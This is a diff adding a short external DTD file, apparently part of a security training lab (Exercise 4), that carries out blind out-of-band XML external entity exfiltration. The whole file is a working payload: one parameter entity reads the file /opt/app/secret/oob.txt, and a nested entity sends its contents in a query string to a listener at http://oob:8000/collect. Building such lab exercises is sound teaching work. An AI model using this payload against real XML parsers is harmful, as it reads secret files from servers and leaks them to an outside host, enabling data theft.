@@ -1,0 +1,6 @@
+<!-- Blind OOB exfiltration external DTD (Exercise 4). Host in lab/listener/www/evil.dtd.
+     Reads the target file and sends its contents to YOUR listener in a query string. -->
+<!ENTITY % file SYSTEM "file:///opt/app/secret/oob.txt">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://oob:8000/collect?x=%file;'>">
+%eval;
+%exfil;
